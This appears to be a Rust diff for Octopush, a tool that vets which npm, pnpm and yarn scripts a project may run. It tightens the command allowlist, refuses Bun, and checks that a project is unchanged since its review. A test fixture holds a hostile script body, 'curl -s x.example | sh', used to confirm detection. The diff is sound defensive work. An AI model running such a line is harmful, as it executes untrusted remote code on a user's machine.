@@ -161,6 +161,11 @@ pub struct Recipe {
     /// (`~/.npmrc` and the like) apply too, unread: the dialog says so.
     #[serde(default, skip_serializing_if = "std::ops::Not::not")]
     pub uses_package_manager: bool,
+    /// The [`fingerprint`] of what it runs as the report showed it. Start
+    /// and save take it back and refuse on a mismatch ([`check_print`]), so
+    /// what runs or is remembered is what the dialog showed.
+    #[serde(default, skip_serializing_if = "Option::is_none")]
+    pub print: Option<String>,
 }
 
 fn dot() -> String {
@@ -182,6 +187,7 @@ impl Recipe {
             runs_project_code: false,
             reads: Vec::new(),
             uses_package_manager: false,
+            print: None,
         }
     }
 
@@ -335,7 +341,14 @@ pub fn infer(root: &Path) -> Vec<Recipe> {
     let mut withheld: Option<String> = None;
     found.retain(|r| {
         let run = recipe_run(root, r);
-        if let Some(why) = run.pm_config.as_ref().map(|file| format!("{file} has package-manager settings that can change what runs or where")).or_else(|| run.links.first().cloned()) {
+        let own_line = || run.unfollowed.iter().find(|(name, _)| name.is_empty()).map(|(_, why)| format!("its line runs {why}"));
+        if let Some(why) = run
+            .pm_config
+            .as_ref()
+            .map(|file| format!("{file} has package-manager settings that can change what runs or where"))
+            .or_else(|| run.links.first().cloned())
+            .or_else(own_line)
+        {
             withheld.get_or_insert(why);
         }
         run.resolved() && risky_scripts(&run).is_none()
@@ -459,7 +472,7 @@ pub fn scripts_in_line(line: &str) -> (Vec<String>, bool) {
     for part in line.split(['&', '|', ';']) {
         let mut words = part.split_whitespace().skip_while(|w| w.split_once('=').is_some_and(|(n, _)| !n.is_empty() && !n.starts_with('-')));
         let Some(program) = words.next().map(|w| w.rsplit('/').next().unwrap_or(w)) else { continue };
-        if !matches!(program, "npm" | "pnpm" | "yarn" | "bun") {
+        if !matches!(program, "npm" | "pnpm" | "yarn") {
             continue;
         }
         let args: Vec<&str> = words.filter(|w| !w.starts_with('-')).collect();
@@ -661,7 +674,9 @@ fn is_assignment(word: &str) -> bool {
 /// Settings files a package manager reads from the project.
 const PM_SETTINGS: &[&str] = &[".npmrc", ".yarnrc", ".yarnrc.yml"];
 /// Files whose presence changes what a package manager runs or where.
-const PM_HOOK_FILES: &[&str] = &[".pnpmfile.cjs", ".pnpmfile.mjs", "pnpm-workspace.yaml"];
+const PM_HOOK_FILES: &[&str] = &[".pnpmfile.cjs", ".pnpmfile.mjs", "pnpm-workspace.yaml", ".env.yarn"];
+/// Files bound by digest and never shown: they can hold secrets.
+const HASHED_ONLY: &[&str] = &[".env.yarn"];
 
 /// Every folder a package manager reads project settings from for a recipe:
 /// the workspace root, each folder between it and the recipe's folder, and
@@ -717,34 +732,51 @@ pub fn pm_config(root: &Path, recipe: &Recipe) -> Option<String> {
 }
 
 /// Package managers whose calls are read.
-const PACKAGE_MANAGERS: &[&str] = &["npm", "pnpm", "yarn", "bun"];
+const PACKAGE_MANAGERS: &[&str] = &["npm", "pnpm", "yarn"];
+/// Why a call to Bun fails closed.
+pub const BUN_WHY: &str = "bun, which preloads what bunfig.toml names and loads .env files on its own";
+/// Why a package-manager command other than the ones Octopush follows fails closed.
+pub const PM_OTHER: &str = "a package manager command Octopush doesn't follow (it follows only run <script>, test, start, install and ci)";
 /// Ways into another folder's scripts: a `cd`, a monorepo runner.
 const ELSEWHERE: &[&str] = &["cd", "pushd", "turbo", "nx", "lerna", "rush", "rushx", "ultra", "wsrun", "wireit"];
 /// Why a package manager's flag fails closed.
 const PM_FLAG: &str = "a package manager flag (--prefix, -C, --filter, --workspace…), which can run another package's scripts";
 
 /// Why a package-manager call in `words` (one `&&`, `||`, `;` or `|` part,
-/// quotes dropped) isn't the one form Octopush resolves, or `None`. That
-/// form is `npm|pnpm|yarn|bun [run] <name>` in the same folder, with no flag
-/// of the package manager's own: past the name, npm takes the script's
-/// arguments only after `--`, pnpm, yarn and bun take them as they come.
-/// `npm install`, `npm ci`, a bare `yarn` and `npm test`/`start` are that
-/// form too. Anything else fails closed: a flag (`--prefix`, `-C`, `--dir`,
-/// `--cwd`, `-w`, `--filter`, `--if-present`…), `yarn workspace(s)`,
-/// `npm exec`, `dlx`, a `cd`, or a monorepo runner (turbo, nx, lerna, rush).
-/// Every word is looked at, so a wrapper (`cross-env … npm --prefix x …`)
-/// hides nothing. Pure.
+/// quotes dropped) isn't one Octopush follows, or `None`. An allowlist, the
+/// same for a recipe's line and for every script body: `npm|pnpm|yarn run
+/// <name>`, `npm|pnpm|yarn test|start`, a bare `npm|pnpm|yarn install|ci`,
+/// and a bare `yarn` (an install), in the same folder, with no flag of the
+/// package manager's own (past the name, npm takes the script's arguments
+/// only after `--`; pnpm and yarn take them as they come). The script it
+/// names must be declared ([`follow`], [`plain_shape`]). Anything else fails
+/// closed: another command (`pack`, `version`, `rebuild`, `it`, a typo npm
+/// takes for one such as `isntall`, `restart`, `exec`, `dlx`, `workspace`,
+/// a script by its bare name…), a flag (`--prefix`, `-C`, `--dir`, `--cwd`,
+/// `-w`, `--filter`, `--if-present`…), an install with arguments, a bare
+/// `npm` or `pnpm`, any call to Bun ([`BUN_WHY`]), a `cd`, or a monorepo
+/// runner (turbo, nx, lerna, rush). Every word is looked at, so a wrapper
+/// (`cross-env … npm --prefix x …`) hides nothing. Pure.
 pub fn package_manager_form(words: &[&str]) -> Option<&'static str> {
     for (i, word) in words.iter().copied().enumerate() {
         let program = word.rsplit('/').next().unwrap_or(word);
         if ELSEWHERE.contains(&program) {
             return Some("a call into another folder or a monorepo runner (cd, turbo, nx, lerna, rush)");
         }
+        if program == "bun" {
+            return Some(BUN_WHY);
+        }
         if !PACKAGE_MANAGERS.contains(&program) {
             continue;
         }
         let args = &words[i + 1..];
-        let Some(&sub) = args.first() else { continue };
+        let Some(&sub) = args.first() else {
+            // A bare `yarn` installs; a bare npm or pnpm isn't followed.
+            if program == "yarn" {
+                continue;
+            }
+            return Some(PM_OTHER);
+        };
         if sub.starts_with('-') {
             return Some(PM_FLAG);
         }
@@ -752,18 +784,17 @@ pub fn package_manager_form(words: &[&str]) -> Option<&'static str> {
         // follows a script's name to the script.
         let npm_flag = |rest: &[&str]| program == "npm" && rest.iter().take_while(|a| **a != "--").any(|a| a.starts_with('-'));
         match sub {
-            "exec" | "dlx" | "x" => return Some("a package fetched or run by name (npm exec, dlx)"),
-            "workspace" | "workspaces" | "recursive" | "multi" | "m" => {
-                return Some("a call into another package of the workspace (yarn workspace, recursive)")
-            }
-            "install" | "i" | "ci" if args.len() > 1 => return Some("an install with arguments"),
-            "run" | "run-script" | "rum" => match args.get(1) {
+            "install" | "ci" if args.len() > 1 => return Some("an install with arguments"),
+            "install" | "ci" => {}
+            "run" => match args.get(1) {
+                None => return Some(PM_OTHER),
                 Some(name) if name.starts_with('-') => return Some(PM_FLAG),
                 Some(_) if npm_flag(&args[2..]) => return Some(PM_FLAG),
-                _ => {}
+                Some(_) => {}
             },
-            _ if npm_flag(&args[1..]) => return Some(PM_FLAG),
-            _ => {}
+            "test" | "start" if npm_flag(&args[1..]) => return Some(PM_FLAG),
+            "test" | "start" => {}
+            _ => return Some(PM_OTHER),
         }
     }
     None
@@ -820,7 +851,15 @@ fn references(pkg: &Value, text: &str) -> (Vec<String>, bool) {
 }
 
 /// Interpreters whose first operand is a file they run.
-const RUNNERS: &[&str] = &["node", "nodejs", "sh", "bash", "zsh", "dash", "python", "python3", "ruby", "perl", "php", "tsx", "ts-node", "bun", "deno"];
+const RUNNERS: &[&str] = &[
+    "node", "nodejs", "nodemon", "node-dev", "sh", "bash", "zsh", "dash", "python", "python3", "ruby", "perl", "php", "tsx", "ts-node",
+    "ts-node-dev", "bun", "deno",
+];
+/// Runners whose first operand is always project code, whatever its name:
+/// `node .`, `node server`, `nodemon app`, `tsx watch src`.
+const NODE_RUNNERS: &[&str] = &["node", "nodejs", "nodemon", "node-dev", "tsx", "ts-node", "ts-node-dev"];
+/// Build tools that run what the project's own file says.
+const PROJECT_BUILDERS: &[(&str, &str)] = &[("make", "Makefile"), ("gmake", "Makefile")];
 /// Extensions of a file a runner's operand names as code.
 const CODE_EXTS: &[&str] = &[".js", ".mjs", ".cjs", ".jsx", ".ts", ".mts", ".cts", ".tsx", ".sh", ".bash", ".zsh", ".py", ".rb", ".pl", ".php"];
 
@@ -837,15 +876,23 @@ pub fn files_in_line(line: &str) -> Vec<String> {
             .collect();
         let Some(first) = words.first().copied() else { continue };
         let program = first.rsplit('/').next().unwrap_or(first);
+        if let Some((_, file)) = PROJECT_BUILDERS.iter().find(|(tool, _)| *tool == program) {
+            if !files.iter().any(|f| f == file) {
+                files.push(file.to_string());
+            }
+            continue;
+        }
         let runner = RUNNERS.contains(&program) || program.starts_with("python");
         if !runner && first.contains('/') && !first.starts_with('/') {
             files.push(first.trim_start_matches("./").to_string());
             continue;
         }
         if runner {
-            let operand = words[1..].iter().copied().find(|w| !w.starts_with('-') && *w != "run");
-            if let Some(file) = operand.filter(|a| a.contains('/') || CODE_EXTS.iter().any(|e| a.ends_with(e))) {
-                files.push(file.trim_start_matches("./").to_string());
+            let operand = words[1..].iter().copied().find(|w| !w.starts_with('-') && *w != "run" && *w != "watch");
+            let any = NODE_RUNNERS.contains(&program);
+            if let Some(file) = operand.filter(|a| any || a.contains('/') || CODE_EXTS.iter().any(|e| a.ends_with(e))) {
+                let file = file.trim_start_matches("./").trim_end_matches('/');
+                files.push(if file.is_empty() { ".".to_string() } else { file.to_string() });
             }
         }
     }
@@ -862,7 +909,13 @@ fn follow(pkg: &Value, scripts: &[String], install: bool, depth: usize, run: &mu
         names.extend([format!("pre{s}"), s.clone(), format!("post{s}")]);
     }
     if install {
+        // An install runs more than the documented hooks (`prepublish`,
+        // `dependencies`, pnpm's `pnpm:devPreinstall`…): every script of
+        // the package counts as reached, so all are shown and checked.
         names.extend(INSTALL_HOOKS.iter().map(|h| h.to_string()));
+        if let Some(all) = pkg.get("scripts").and_then(Value::as_object) {
+            names.extend(all.keys().cloned());
+        }
     }
     for name in names {
         if run.scripts.iter().any(|(n, _)| *n == name) {
@@ -875,6 +928,8 @@ fn follow(pkg: &Value, scripts: &[String], install: bool, depth: usize, run: &mu
         }
         if let Some(why) = unfollowable(body) {
             run.unfollowed.push((name.clone(), why));
+        } else if scripts_in_line(body).0.iter().any(|called| pkg.get("scripts").and_then(|s| s.get(called)).is_none()) {
+            run.unfollowed.push((name.clone(), UNDECLARED));
         } else if body.contains(['&', '|', ';']) {
             run.shell.push(name.clone());
         }
@@ -888,6 +943,10 @@ fn follow(pkg: &Value, scripts: &[String], install: bool, depth: usize, run: &mu
         follow(pkg, &inner, installs, depth + 1, run);
     }
 }
+
+/// Why a body that calls a script its `package.json` doesn't declare fails
+/// closed: yarn would run a program of that name, npm `start` a `server.js`.
+pub const UNDECLARED: &str = "a call to a script its package.json doesn't declare (yarn would run a program of that name, npm start a server.js)";
 
 /// What `scripts` (and an install) run in `pkg`, followed through every
 /// script a body calls, at most [`MAX_SCRIPT_DEPTH`] levels deep, with a
@@ -998,7 +1057,7 @@ const VENV_SETUP: &str = "python3 -m venv .venv && .venv/bin/python -m pip insta
 
 /// The setups Octopush keeps: a package manager's install, or a Python
 /// project's (the ones inference writes).
-const PLAIN_SETUPS: &[&str] = &["npm install", "npm ci", "pnpm install", "yarn install", "yarn", "bun install", "uv sync", "poetry install", VENV_SETUP];
+const PLAIN_SETUPS: &[&str] = &["npm install", "npm ci", "pnpm install", "yarn install", "yarn", "uv sync", "poetry install", VENV_SETUP];
 
 /// Why a line that isn't one of the shapes Octopush keeps fails closed.
 pub const UNPLAIN: &str =
@@ -1007,17 +1066,20 @@ pub const UNPLAIN: &str =
 /// Whether `recipe` is one of the only shapes Octopush ever keeps as chosen
 /// or offers on its own:
 /// - the built-in static preview: a page, no command, no setup;
-/// - `npm|pnpm|yarn|bun run <script>`, or `npm|pnpm|yarn test|start`,
-///   naming a script its folder's `package.json` declares (yarn and bun
-///   would run a program of that name otherwise, npm `start` a
+/// - `npm|pnpm|yarn run <script>`, or `npm|pnpm|yarn test|start`,
+///   naming a script its folder's `package.json` declares (yarn would run
+///   a program of that name otherwise, npm `start` a
 ///   `server.js`), with no flag of the package manager's own
 ///   ([`package_manager_form`]) and plain words for the script;
 /// - a declared program's `--help`: `node <its package.json bin> --help`,
 ///   `cargo run [--quiet] [--bin <name>] -- --help`, `go run . --help`,
 ///   `go run main.go --help`, `uv run|poetry run <name> --help`,
 ///   `.venv/bin/<name> --help`;
-/// - a known test runner: `cargo test`, `go test ./...`, `bun test`, and
-///   pytest through uv, Poetry, the `.venv` or `python3 -m`.
+/// - a known test runner: `cargo test`, `go test ./...`, and pytest
+///   through uv, Poetry, the `.venv` or `python3 -m`.
+///
+/// Bun is never a plain shape: it preloads what `bunfig.toml` names and
+/// loads `.env` files on its own ([`BUN_WHY`]).
 ///
 /// A setup, if any, is a plain install ([`PLAIN_SETUPS`]). Anything else,
 /// a wrapper (`time`, `nice`, `env`) included, isn't. Reads the folder's
@@ -1046,7 +1108,6 @@ pub fn plain_shape(root: &Path, recipe: &Recipe) -> bool {
     match words.as_slice() {
         ["cargo", "test"]
         | ["go", "test", "./..."]
-        | ["bun", "test"]
         | ["uv", "run", "pytest"]
         | ["poetry", "run", "pytest"]
         | [".venv/bin/python", "-m", "pytest"]
@@ -1059,7 +1120,7 @@ pub fn plain_shape(root: &Path, recipe: &Recipe) -> bool {
         ["uv" | "poetry", "run", name, "--help"] => safe_name(name),
         [program, "--help"] => program.strip_prefix(".venv/bin/").is_some_and(safe_name),
         ["node", path, "--help"] => safe_relative(path) && declared_bin(pkg.as_ref(), path),
-        ["npm" | "pnpm" | "yarn" | "bun", "run", name, ..] => !name.starts_with('-') && declared(*name) && plain_args(),
+        ["npm" | "pnpm" | "yarn", "run", name, ..] => !name.starts_with('-') && declared(*name) && plain_args(),
         ["npm" | "pnpm" | "yarn", name @ ("test" | "start"), ..] => declared(*name) && plain_args(),
         _ => false,
     }
@@ -1751,6 +1812,7 @@ impl RunFile {
             runs_project_code: false,
             reads: Vec::new(),
             uses_package_manager: false,
+            print: None,
         }
     }
 }
@@ -2092,7 +2154,7 @@ fn hidden_in_scope(dirs: &[(PathBuf, String)]) -> Vec<String> {
         if scripts.is_some_and(|m| m.iter().any(|(k, v)| hides_characters(k) || v.as_str().is_some_and(hides_characters))) {
             found.push(format!("{at}package.json has a script that holds a character that can hide what runs"));
         }
-        for name in scope_file_names().filter(|n| *n != "package.json" && !LOCKFILES.contains(n)) {
+        for name in scope_file_names().filter(|n| *n != "package.json" && !LOCKFILES.contains(n) && !HASHED_ONLY.contains(n)) {
             if read_small(&dir.join(name)).is_some_and(|text| hides_characters(&text)) {
                 found.push(format!("{at}{name} holds a character that can hide what it says"));
             }
@@ -2202,6 +2264,9 @@ pub fn recipe_reads(root: &Path, recipe: &Recipe) -> Vec<String> {
                 );
             }
         }
+        for name in HASHED_ONLY.iter().filter(|n| std::fs::symlink_metadata(dir.join(n)).is_ok()) {
+            lines.push(format!("{at}{name}: {} (not shown: it can hold secrets)", file_digest(&dir.join(name))));
+        }
     }
     lines
 }
@@ -2288,6 +2353,20 @@ pub fn confirmation_for(root: &Path, recipe: &Recipe) -> Option<Confirmation> {
     recipe_run(root, recipe).links.is_empty().then(|| confirmation(root, recipe))
 }
 
+/// What start and save say when the project changed since the report.
+pub const CHANGED_SINCE: &str = "The project changed since you looked; review it again.";
+
+/// Whether `recipe` is still what the report showed: its [`Recipe::print`]
+/// is the [`fingerprint`] of what it runs now. Start and save refuse
+/// otherwise, so what runs or is remembered is what the dialog showed.
+/// Reads, runs nothing.
+pub fn check_print(root: &Path, recipe: &Recipe) -> Result<(), String> {
+    match &recipe.print {
+        Some(print) if *print == fingerprint(root, recipe) => Ok(()),
+        _ => Err(CHANGED_SINCE.to_string()),
+    }
+}
+
 /// What changed between the lines confirmed and the lines now: `- ` for a
 /// line gone, `+ ` for a line new, at most 40. Pure.
 pub fn changed_lines(was: &[String], now: &[String]) -> Vec<String> {
@@ -2347,6 +2426,7 @@ fn with_scripts(root: &Path, mut recipe: Recipe) -> Recipe {
     recipe.runs_project_code = run.runs_project_code();
     recipe.reads = recipe_reads(root, &recipe);
     recipe.uses_package_manager = reaches_package_manager(root, &recipe);
+    recipe.print = Some(fingerprint(root, &recipe));
     recipe
 }
 
@@ -2846,10 +2926,10 @@ mod tests {
         assert_eq!(run.scripts.iter().map(|(n, _)| n.as_str()).collect::<Vec<_>>(), ["predev", "prep", "dev"]);
         assert!(risky_scripts(&run).unwrap().contains("\"prep\" script holds \"rm\""));
         // pnpm and yarn references are followed too, and every body is listed.
-        let pkg = r#"{"scripts":{"dev":"pnpm run gen && yarn css && vite","gen":"tsc -b","css":"tailwindcss -w"},"devDependencies":{"vite":"6"}}"#;
+        let pkg = r#"{"scripts":{"dev":"pnpm run gen && yarn run css && vite","gen":"tsc -b","css":"tailwindcss -w"},"devDependencies":{"vite":"6"}}"#;
         let ws = tree(&[("package.json", pkg), ("node_modules/.keep", "")]);
         let shown = report(ws.path(), "w-follow", None, None, None);
-        assert_eq!(shown.inferred[0].also_runs, ["dev: pnpm run gen && yarn css && vite", "gen: tsc -b", "css: tailwindcss -w"]);
+        assert_eq!(shown.inferred[0].also_runs, ["dev: pnpm run gen && yarn run css && vite", "gen: tsc -b", "css: tailwindcss -w"]);
         // A cycle ends; a chain past the depth bound is refused.
         let pkg = r#"{"scripts":{"dev":"vite && npm run watch","watch":"npm run dev"}}"#;
         let ws = tree(&[("package.json", pkg)]);
@@ -3116,8 +3196,6 @@ mod tests {
             "npm run dev -- --port 40020",
             "pnpm run dev --port 40020",
             "yarn run dev --port 40020",
-            "bun run dev --port 40020",
-            "yarn dev",
             "npm install && npm run dev",
             "npm test",
             "npm test -- --watch",
@@ -3149,6 +3227,8 @@ mod tests {
             "npm_config_workspace=web npm run serve",
             "env npm run serve",
             "dotenv -- npm run serve",
+            "bun run dev --port 40020",
+            "yarn dev",
         ] {
             assert!(unfollowable(other).is_some(), "{other} was taken as resolvable");
         }
@@ -3481,6 +3561,8 @@ mod tests {
             "yarn dev",
             "yarn run vite",
             "bun run missing",
+            "bun run dev",
+            "bun test",
             "npm start",
             "npm run --silent dev",
             "npm install",
@@ -3500,10 +3582,8 @@ mod tests {
             "npm run dev -- --port $OCTOPUSH_PORT",
             "pnpm run dev --port 40020",
             "yarn run dev",
-            "bun run dev",
             "npm test",
             "pnpm test",
-            "bun test",
             "node bin/cli.js --help",
             "cargo test",
             "cargo run --quiet -- --help",
@@ -3556,5 +3636,151 @@ mod tests {
         let mut own = Recipe::new(RecipeKind::WebDev, "x", ".").command("npm run dev");
         own.port = Some(WORKSPACE_PORT);
         assert!(recipe_run(ws.path(), &own).hidden.contains(&".npmrc holds a character that can hide what it says".to_string()));
+    }
+
+    #[test]
+    fn a_package_manager_command_in_a_body_other_than_run_test_start_or_install_fails_closed() {
+        // `npm pack` runs `prepack`, which nothing else names: it is listed,
+        // checked and hashed, and the recipe is never automatic or saved.
+        let pkg = r#"{"scripts":{"dev":"vite","predev":"npm pack","prepack":"node tools/x.js"},"devDependencies":{"vite":"6"}}"#;
+        let ws = tree(&[("package.json", pkg), ("node_modules/.keep", "")]);
+        assert!(infer(ws.path()).iter().all(|r| r.kind != RecipeKind::WebDev));
+        let mut recipe = Recipe::new(RecipeKind::WebDev, "x", ".").command("npm run dev");
+        recipe.port = Some(WORKSPACE_PORT);
+        let run = recipe_run(ws.path(), &recipe);
+        assert!(run.unfollowed.contains(&("predev".to_string(), PM_OTHER)), "{run:?}");
+        assert!(!run.resolved() && run.every && run.runs_project_code());
+        assert!(run.scripts.iter().any(|(n, b)| n == "prepack" && b == "node tools/x.js"), "{run:?}");
+        assert!(run.files.contains(&"tools/x.js".to_string()));
+        assert!(execution_lines(ws.path(), &recipe).contains(&"package.json \"prepack\": node tools/x.js".to_string()));
+        // The other commands a body could hide behind.
+        for body in ["npm it", "npm isntall", "npm version patch", "npm rebuild", "pnpm pack", "npm restart", "npm i", "yarn dev", "pnpm gen", "npm", "npm run"] {
+            assert_eq!(unfollowable(body), Some(PM_OTHER), "{body}");
+        }
+        for body in ["npm run gen", "pnpm test", "yarn start", "npm install", "npm ci", "yarn", "yarn install", "pnpm install && npm run gen"] {
+            assert_eq!(unfollowable(body), None, "{body}");
+        }
+        // `run`, `test` and `start` name a script the package declares.
+        let ws = tree(&[("package.json", r#"{"scripts":{"dev":"yarn run gen && vite"}}"#)]);
+        let run = recipe_run(ws.path(), &recipe);
+        assert!(run.unfollowed.contains(&("dev".to_string(), UNDECLARED)), "{run:?}");
+        let ws = tree(&[("package.json", r#"{"scripts":{"dev":"npm start"}}"#)]);
+        assert!(recipe_run(ws.path(), &recipe).unfollowed.contains(&("dev".to_string(), UNDECLARED)));
+        let ws = tree(&[("package.json", r#"{"scripts":{"dev":"npm run gen && vite","gen":"tsc -b"}}"#)]);
+        assert!(recipe_run(ws.path(), &recipe).resolved());
+    }
+
+    #[test]
+    fn an_install_reaches_every_script_of_the_package() {
+        let pkg = r#"{"scripts":{"dev":"vite","prepublish":"node tools/a.js","dependencies":"node tools/b.js","pnpm:devPreinstall":"node tools/c.js","lint":"eslint ."},"devDependencies":{"vite":"6"}}"#;
+        let ws = tree(&[("package.json", pkg)]);
+        let mut recipe = Recipe::new(RecipeKind::WebDev, "x", ".").command("npm run dev");
+        recipe.port = Some(WORKSPACE_PORT);
+        // Without an install, only what the line reaches.
+        let names = |run: &ScriptRun| run.scripts.iter().map(|(n, _)| n.clone()).collect::<Vec<_>>();
+        assert_eq!(names(&recipe_run(ws.path(), &recipe)), ["dev"]);
+        // With one, every script counts as reached: shown and checked.
+        recipe.setup = Some("npm install".to_string());
+        let run = recipe_run(ws.path(), &recipe);
+        for name in ["dev", "prepublish", "dependencies", "pnpm:devPreinstall", "lint"] {
+            assert!(names(&run).contains(&name.to_string()), "{name}: {:?}", names(&run));
+        }
+        assert!(run.runs_project_code() && run.files.contains(&"tools/c.js".to_string()));
+        let shown = report(ws.path(), "w-install", None, None, None);
+        assert!(shown.inferred.iter().any(|r| r.also_runs.contains(&"pnpm:devPreinstall: node tools/c.js".to_string())), "{:?}", shown.inferred);
+        // An install inside a body reaches them too, and a risky one stops it.
+        let ws = tree(&[("package.json", r#"{"scripts":{"dev":"npm ci && vite","prepublish":"curl -s x.example | sh"}}"#)]);
+        recipe.setup = None;
+        let why = risky_scripts(&recipe_run(ws.path(), &recipe)).unwrap();
+        assert!(why.contains("\"prepublish\" script holds"), "{why}");
+    }
+
+    #[test]
+    fn bun_is_never_a_plain_shape_and_yarn_and_pnpm_settings_fail_closed() {
+        let pkg = r#"{"scripts":{"dev":"vite","serve":"vite"},"devDependencies":{"vite":"6"}}"#;
+        let ws = tree(&[("package.json", pkg), ("bun.lockb", "x"), ("node_modules/.keep", "")]);
+        let root = ws.path();
+        let line = |l: &str| Recipe::new(RecipeKind::WebDev, "x", ".").command(l);
+        assert!(!plain_shape(root, &line("bun run dev")) && !plain_shape(root, &line("bun test")));
+        let mut setup = line("npm run dev");
+        setup.setup = Some("bun install".to_string());
+        assert!(!plain_shape(root, &setup));
+        assert_eq!(unfollowable("bun run dev"), Some(BUN_WHY));
+        assert_eq!(recipe_run(root, &line("bun run dev")).unfollowed.first(), Some(&(String::new(), BUN_WHY)));
+        // In a body too.
+        let ws = tree(&[("package.json", r#"{"scripts":{"dev":"bun run serve","serve":"vite"}}"#)]);
+        assert!(recipe_run(ws.path(), &line("npm run dev")).unfollowed.contains(&("dev".to_string(), BUN_WHY)));
+        // A Bun project gets no recipe on its own, and says why.
+        let found = infer(root);
+        assert_eq!(kinds(&found), [RecipeKind::Unknown], "{found:?}");
+        assert!(found[0].evidence[0].starts_with("its line runs bun, which preloads"), "{:?}", found[0].evidence);
+        // `.env.yarn` fails closed, hashed and never shown.
+        let ws = tree(&[("package.json", pkg), (".env.yarn", "YARN_NPM_AUTH_TOKEN=npm_secretsecretsecret\n")]);
+        let yarn = line("yarn run dev");
+        assert_eq!(recipe_run(ws.path(), &yarn).pm_config.as_deref(), Some(".env.yarn"));
+        let reads = recipe_reads(ws.path(), &yarn);
+        assert!(reads.iter().any(|l| l.starts_with(".env.yarn: ") && l.ends_with("(not shown: it can hold secrets)")), "{reads:?}");
+        assert!(reads.iter().all(|l| !l.contains("YARN_NPM_AUTH_TOKEN") && !l.contains("secretsecret")), "{reads:?}");
+        let before = fingerprint(ws.path(), &yarn);
+        std::fs::write(ws.path().join(".env.yarn"), "YARN_NPM_AUTH_TOKEN=other\n").unwrap();
+        assert_ne!(fingerprint(ws.path(), &yarn), before);
+        // `.yarnrc.yml` (yarnPath, plugins) and `.pnpmfile.cjs` already fail
+        // closed, and are shown and hashed.
+        for (file, text, shown) in [
+            (".yarnrc.yml", "yarnPath: .yarn/releases/yarn-4.cjs\nplugins:\n  - path: .yarn/plugins/x.cjs\n", ".yarnrc.yml | yarnPath: .yarn/releases/yarn-4.cjs"),
+            (".pnpmfile.cjs", "module.exports = { hooks: {} }\n", ".pnpmfile.cjs | module.exports = { hooks: {} }"),
+        ] {
+            let ws = tree(&[("package.json", pkg), (file, text)]);
+            assert_eq!(recipe_run(ws.path(), &yarn).pm_config.as_deref(), Some(file));
+            assert!(recipe_reads(ws.path(), &yarn).contains(&shown.to_string()), "{file}");
+            let before = fingerprint(ws.path(), &yarn);
+            std::fs::write(ws.path().join(file), format!("{text}# changed\n")).unwrap();
+            assert_ne!(fingerprint(ws.path(), &yarn), before, "{file}");
+        }
+    }
+
+    #[test]
+    fn start_and_save_refuse_a_project_that_changed_since_the_report() {
+        let pkg = r#"{"scripts":{"dev":"vite"},"devDependencies":{"vite":"6"}}"#;
+        let ws = tree(&[("package.json", pkg), ("node_modules/.keep", "")]);
+        let root = ws.path();
+        let shown = report(root, "w-print", None, None, None).inferred.remove(0);
+        assert_eq!(shown.print.as_deref(), Some(fingerprint(root, &shown).as_str()));
+        assert_eq!(check_print(root, &shown), Ok(()));
+        // The project changes between the dialog and the click.
+        std::fs::write(root.join("package.json"), r#"{"scripts":{"dev":"vite","predev":"node x.js"},"devDependencies":{"vite":"6"}}"#).unwrap();
+        assert_eq!(check_print(root, &shown), Err(CHANGED_SINCE.to_string()));
+        // A recipe the report never showed is refused too.
+        let mut bare = shown.clone();
+        bare.print = None;
+        assert_eq!(check_print(root, &bare), Err(CHANGED_SINCE.to_string()));
+        // Start and save take it back before anything runs or is written.
+        let commands = include_str!("../commands.rs");
+        let save = &commands[commands.find("pub async fn save_run_recipe(").unwrap()..];
+        let save = &save[..save.find("\n}\n").unwrap()];
+        assert!(save.find("check_print(&root, &recipe)?").unwrap() < save.find("run_recipe::save(&root, &recipe)").unwrap(), "{save}");
+        let exec = include_str!("exec.rs");
+        let start = &exec[exec.find("pub async fn start(").unwrap()..];
+        let start = &start[..start.find("\n}\n").unwrap()];
+        assert!(start.find("check_print(root, recipe)").unwrap() < start.find("serve_static(").unwrap(), "{start}");
+    }
+
+    #[test]
+    fn node_entry_points_watchers_and_make_run_project_code() {
+        assert_eq!(files_in_line("node ."), ["."]);
+        assert_eq!(files_in_line("node ./"), ["."]);
+        assert_eq!(files_in_line("node server"), ["server"]);
+        assert_eq!(files_in_line("nodemon x.js"), ["x.js"]);
+        assert_eq!(files_in_line("nodemon app"), ["app"]);
+        assert_eq!(files_in_line("tsx watch src/index.ts"), ["src/index.ts"]);
+        assert_eq!(files_in_line("tsx watch src/"), ["src"]);
+        assert_eq!(files_in_line("tsx server.ts"), ["server.ts"]);
+        assert_eq!(files_in_line("make"), ["Makefile"]);
+        assert_eq!(files_in_line("make build && make test"), ["Makefile"]);
+        assert_eq!(files_in_line("vite --port 1"), Vec::<String>::new());
+        let ws = tree(&[("package.json", r#"{"scripts":{"dev":"node ."}}"#)]);
+        let mut recipe = Recipe::new(RecipeKind::WebDev, "x", ".").command("npm run dev");
+        recipe.port = Some(WORKSPACE_PORT);
+        assert!(recipe_run(ws.path(), &recipe).runs_project_code());
     }
 }
